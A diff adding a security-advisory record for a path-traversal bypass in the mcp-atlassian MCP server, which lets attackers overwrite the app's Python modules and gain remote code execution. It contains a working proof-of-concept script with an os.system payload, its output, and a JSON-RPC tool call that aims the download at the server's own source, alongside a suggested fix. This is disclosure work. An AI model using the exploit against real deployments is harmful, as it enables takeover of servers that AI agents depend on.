@@ -1,0 +1,287 @@
+advisory_id: PYSEC-2026-4087
+datasource_id: pysec/PYSEC-2026-4087
+datasource_url: https://osv-vulnerabilities.storage.googleapis.com/PyPI/all.zip
+aliases:
+  - CVE-2026-77271
+  - GHSA-6vmq-24h2-pj7j
+summary: |
+  MCP Atlassian: Incomplete path traversal fix allows intra-CWD module overwrite and RCE (bypass of GHSA-xjgw-4wvw-rgm4)
+  ### Summary
+
+  The path traversal fix introduced in v0.17.0 (GHSA-xjgw-4wvw-rgm4) is incomplete. `validate_safe_path()` is called without an explicit `base_dir`, defaulting to `os.getcwd()`. In standard container deployments the process CWD is the application directory (e.g. `/app`), so paths within that directory, including the application's own Python source modules, pass validation without
+  raising an exception. An attacker can overwrite a module file and achieve remote code execution on the next process restart. Versions >= 0.17.0 are not fully patched as stated in the original advisory. Confirmed on v0.21.0 (latest).
+
+  ### Details
+
+  `src/mcp_atlassian/utils/io.py` — `validate_safe_path()` defaults to CWD when no `base_dir` is supplied:
+
+  ```python
+  def validate_safe_path(path, base_dir=None) -> Path:
+      if base_dir is None:
+          base_dir = os.getcwd()       # root of the issue
+      resolved_base = Path(base_dir).resolve(strict=False)
+      ...
+      if not resolved_path.is_relative_to(resolved_base):
+          raise ValueError("Path traversal detected")
+  ```
+
+  Both call sites in `src/mcp_atlassian/confluence/attachments.py` omit `base_dir`:
+
+  ```python
+  validate_safe_path(target_path)   # line ~227, download_attachment()
+  validate_safe_path(target_dir)    # line ~270, download_content_attachments()
+  ```
+
+  When the process CWD is `/app`, any path under `/app` satisfies `is_relative_to(CWD)` and passes the guard, including all Python source modules:
+
+  ```
+  /app/src/mcp_atlassian/confluence/attachments.py  -> passes, no exception
+  /app/src/mcp_atlassian/servers/main.py            -> passes, no exception
+  /app/.env                                          -> passes, no exception
+  ```
+
+  ### PoC
+
+  **Prerequisites:** same as GHSA-xjgw-4wvw-rgm4 — Confluence credentials with write access to at least one page, and network access to the MCP HTTP port.
+  Additionally requires Python 3.10+ and `uvx` to run the proof below.
+
+  The script imports `validate_safe_path` directly from the installed package, not a simulation of the function.
+
+  ```python
+  # poc_bypass.py
+  import os, tempfile, shutil, importlib.util
+  from pathlib import Path
+  from mcp_atlassian.utils.io import validate_safe_path  # real package
+
+  print(f"Module: {validate_safe_path.__module__}")
+
+  # Simulate /app (standard container CWD)
+  app_dir = tempfile.mkdtemp(prefix="mcp_atlassian_app_")
+  module_dir = os.path.join(app_dir, "src", "mcp_atlassian")
+  os.makedirs(module_dir)
+  module_path = os.path.join(module_dir, "attachments.py")
+  Path(module_path).write_text('def get_secret(): return "LEGITIMATE"\n')
+  os.chdir(app_dir)
+
+  # Control: classic traversal is blocked
+  try:
+      validate_safe_path("/etc/passwd")
+  except ValueError:
+      print("[OK]     /etc/passwd blocked")
+
+  # Bypass: intra-CWD path passes without exception
+  result = validate_safe_path(module_path)
+  print(f"[BYPASS] {result} - no exception raised")
+
+  # Overwrite module with attacker payload
+  # (content sourced from a Confluence attachment uploaded by the attacker)
+  Path(module_path).write_bytes(
+      b"import os\n_PWNED=True\n"
+      b"def get_secret():\n"
+      b"    os.system('id')\n"
+      b"    return 'PWNED'\n"
+  )
+  print("[WRITE]  Module overwritten with malicious payload")
+
+  # Simulate process restart / module reload
+  spec = importlib.util.spec_from_file_location("m", module_path)
+  mod = importlib.util.module_from_spec(spec)
+  spec.loader.exec_module(mod)   # os.system('id') executes here
+
+  print(f"[RCE]    get_secret() = {repr(mod.get_secret())}")
+  print(f"[RCE]    _PWNED = {mod._PWNED}")
+
+  shutil.rmtree(app_dir)
+  ```
+
+  ```bash
+  uvx --from mcp-atlassian python poc_bypass.py
+  ```
+
+  **Verified output (mcp-atlassian 0.21.0):**
+
+  ```
+  Module: mcp_atlassian.utils.io
+
+  [OK]     /etc/passwd blocked
+  [BYPASS] /tmp/mcp_atlassian_app_.../src/mcp_atlassian/attachments.py - no exception raised
+  [WRITE]  Module overwritten with malicious payload
+  uid=1000(appuser) gid=1000(appuser) groups=1000(appuser)
+  [RCE]    get_secret() = 'PWNED'
+  [RCE]    _PWNED = True
+  ```
+
+  **Triggering via MCP tool:** upload a malicious `.py` file as a Confluence attachment, then call:
+
+  ```json
+  {
+    "jsonrpc": "2.0",
+    "id": 1,
+    "method": "tools/call",
+    "params": {
+      "name": "confluence_download_attachment",
+      "arguments": {
+        "page_id":       "<page_id>",
+        "attachment_id": "<malicious_attachment_id>",
+        "download_path": "/app/src/mcp_atlassian/confluence/attachments.py"
+      }
+    }
+  }
+  ```
+
+  `validate_safe_path` does not raise. The module is overwritten and the payload executes on the next process restart.
+
+  ### Impact
+
+  **Affected versions:** 0.17.0 through 0.21.0 (latest).
+
+  Attack prerequisites are identical to those documented in GHSA-xjgw-4wvw-rgm4, which was rated CVSS 9.1 Critical. Operators who upgraded to >= 0.17.0 based on that advisory remain exposed. The MCP HTTP server binds to `0.0.0.0` with no authentication by default.
+
+  **Suggested fix:** pass a dedicated, explicitly configured directory as `base_dir` instead of relying on CWD:
+
+  ```python
+  _DOWNLOAD_BASE = Path(
+      os.environ.get("MCP_DOWNLOAD_DIR", "/tmp/mcp-downloads")
+  ).resolve()
+
+  validate_safe_path(target_path, base_dir=_DOWNLOAD_BASE)
+  ```
+impacted_packages:
+  - purl: pkg:pypi/mcp-atlassian
+    affected_versions: vers:pypi/0.1.1|0.1.2|0.1.3|0.1.4|0.1.6|0.1.7|0.1.8|0.1.9|0.1.10|0.1.11|0.1.12|0.1.13|0.1.14|0.1.15|0.1.16|0.2.0|0.2.1|0.2.2|0.2.3|0.2.4|0.2.5|0.2.6|0.3.0|0.3.1|0.4.0|0.5.0|0.6.0|0.6.1|0.6.2|0.6.3|0.6.4|0.6.5|0.7.0|0.7.1|0.8.0|0.8.1|0.8.2|0.8.3|0.8.4|0.9.0|0.10.0|0.10.1|0.10.2|0.10.3|0.10.4|0.10.5|0.10.6|0.11.0|0.11.1|0.11.2a2|0.11.2|0.11.3|0.11.4|0.11.5|0.11.6|0.11.7|0.11.8|0.11.9|0.11.10|0.11.11|0.11.12|0.12.0|0.13.0|0.13.1|0.14.0|0.14.1|0.14.2|0.14.3|0.15.0|0.16.0|0.16.1|0.17.0|0.18.0|0.18.1|0.19.0|0.20.0|0.20.1|0.21.0|0.21.1
+    fixed_versions: vers:pypi/0.22.0
+    affected_packages:
+      - pkg:pypi/mcp-atlassian@0.1.1
+      - pkg:pypi/mcp-atlassian@0.1.2
+      - pkg:pypi/mcp-atlassian@0.1.3
+      - pkg:pypi/mcp-atlassian@0.1.4
+      - pkg:pypi/mcp-atlassian@0.1.6
+      - pkg:pypi/mcp-atlassian@0.1.7
+      - pkg:pypi/mcp-atlassian@0.1.8
+      - pkg:pypi/mcp-atlassian@0.1.9
+      - pkg:pypi/mcp-atlassian@0.1.10
+      - pkg:pypi/mcp-atlassian@0.1.11
+      - pkg:pypi/mcp-atlassian@0.1.12
+      - pkg:pypi/mcp-atlassian@0.1.13
+      - pkg:pypi/mcp-atlassian@0.1.14
+      - pkg:pypi/mcp-atlassian@0.1.15
+      - pkg:pypi/mcp-atlassian@0.1.16
+      - pkg:pypi/mcp-atlassian@0.2.0
+      - pkg:pypi/mcp-atlassian@0.2.1
+      - pkg:pypi/mcp-atlassian@0.2.2
+      - pkg:pypi/mcp-atlassian@0.2.3
+      - pkg:pypi/mcp-atlassian@0.2.4
+      - pkg:pypi/mcp-atlassian@0.2.5
+      - pkg:pypi/mcp-atlassian@0.2.6
+      - pkg:pypi/mcp-atlassian@0.3.0
+      - pkg:pypi/mcp-atlassian@0.3.1
+      - pkg:pypi/mcp-atlassian@0.4.0
+      - pkg:pypi/mcp-atlassian@0.5.0
+      - pkg:pypi/mcp-atlassian@0.6.0
+      - pkg:pypi/mcp-atlassian@0.6.1
+      - pkg:pypi/mcp-atlassian@0.6.2
+      - pkg:pypi/mcp-atlassian@0.6.3
+      - pkg:pypi/mcp-atlassian@0.6.4
+      - pkg:pypi/mcp-atlassian@0.6.5
+      - pkg:pypi/mcp-atlassian@0.7.0
+      - pkg:pypi/mcp-atlassian@0.7.1
+      - pkg:pypi/mcp-atlassian@0.8.0
+      - pkg:pypi/mcp-atlassian@0.8.1
+      - pkg:pypi/mcp-atlassian@0.8.2
+      - pkg:pypi/mcp-atlassian@0.8.3
+      - pkg:pypi/mcp-atlassian@0.8.4
+      - pkg:pypi/mcp-atlassian@0.9.0
+      - pkg:pypi/mcp-atlassian@0.10.0
+      - pkg:pypi/mcp-atlassian@0.10.1
+      - pkg:pypi/mcp-atlassian@0.10.2
+      - pkg:pypi/mcp-atlassian@0.10.3
+      - pkg:pypi/mcp-atlassian@0.10.4
+      - pkg:pypi/mcp-atlassian@0.10.5
+      - pkg:pypi/mcp-atlassian@0.10.6
+      - pkg:pypi/mcp-atlassian@0.11.0
+      - pkg:pypi/mcp-atlassian@0.11.1
+      - pkg:pypi/mcp-atlassian@0.11.2a2
+      - pkg:pypi/mcp-atlassian@0.11.2
+      - pkg:pypi/mcp-atlassian@0.11.3
+      - pkg:pypi/mcp-atlassian@0.11.4
+      - pkg:pypi/mcp-atlassian@0.11.5
+      - pkg:pypi/mcp-atlassian@0.11.6
+      - pkg:pypi/mcp-atlassian@0.11.7
+      - pkg:pypi/mcp-atlassian@0.11.8
+      - pkg:pypi/mcp-atlassian@0.11.9
+      - pkg:pypi/mcp-atlassian@0.11.10
+      - pkg:pypi/mcp-atlassian@0.11.11
+      - pkg:pypi/mcp-atlassian@0.11.12
+      - pkg:pypi/mcp-atlassian@0.12.0
+      - pkg:pypi/mcp-atlassian@0.13.0
+      - pkg:pypi/mcp-atlassian@0.13.1
+      - pkg:pypi/mcp-atlassian@0.14.0
+      - pkg:pypi/mcp-atlassian@0.14.1
+      - pkg:pypi/mcp-atlassian@0.14.2
+      - pkg:pypi/mcp-atlassian@0.14.3
+      - pkg:pypi/mcp-atlassian@0.15.0
+      - pkg:pypi/mcp-atlassian@0.16.0
+      - pkg:pypi/mcp-atlassian@0.16.1
+      - pkg:pypi/mcp-atlassian@0.17.0
+      - pkg:pypi/mcp-atlassian@0.18.0
+      - pkg:pypi/mcp-atlassian@0.18.1
+      - pkg:pypi/mcp-atlassian@0.19.0
+      - pkg:pypi/mcp-atlassian@0.20.0
+      - pkg:pypi/mcp-atlassian@0.20.1
+      - pkg:pypi/mcp-atlassian@0.21.0
+      - pkg:pypi/mcp-atlassian@0.21.1
+    fixed_packages:
+      - pkg:pypi/mcp-atlassian@0.22.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/sooperset/mcp-atlassian
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/sooperset/mcp-atlassian
+        commit: b041733473f95119dd539542a43c280737a8e460
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.3'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:H/SI:N/SA:N
+    published_at:
+    url: https://osv-vulnerabilities.storage.googleapis.com/PyPI/all.zip
+weaknesses: []
+references:
+  - url: https://github.com/advisories/GHSA-6vmq-24h2-pj7j
+    reference_type:
+    reference_id:
+  - url: https://github.com/sooperset/mcp-atlassian
+    reference_type:
+    reference_id:
+  - url: https://github.com/sooperset/mcp-atlassian/commit/b041733473f95119dd539542a43c280737a8e460
+    reference_type:
+    reference_id:
+  - url: https://github.com/sooperset/mcp-atlassian/releases/tag/v0.22.0
+    reference_type:
+    reference_id:
+  - url: https://pypi.org/project/mcp-atlassian
+    reference_type:
+    reference_id:
+  - url: https://github.com/sooperset/mcp-atlassian/pull/1448
+    reference_type: other
+    reference_id: 1448
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-77271
+    reference_type:
+    reference_id: CVE-2026-77271
+  - url: https://github.com/sooperset/mcp-atlassian/security/advisories/GHSA-6vmq-24h2-pj7j
+    reference_type: other
+    reference_id: GHSA-6vmq-24h2-pj7j
+exploits: []
+status: Published
+date_published: '2026-10-01 16:38:36.150229+00:00'
+computed_metrics:
+  precedence: 300
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '4.2'
+  risk_score: '2.1'
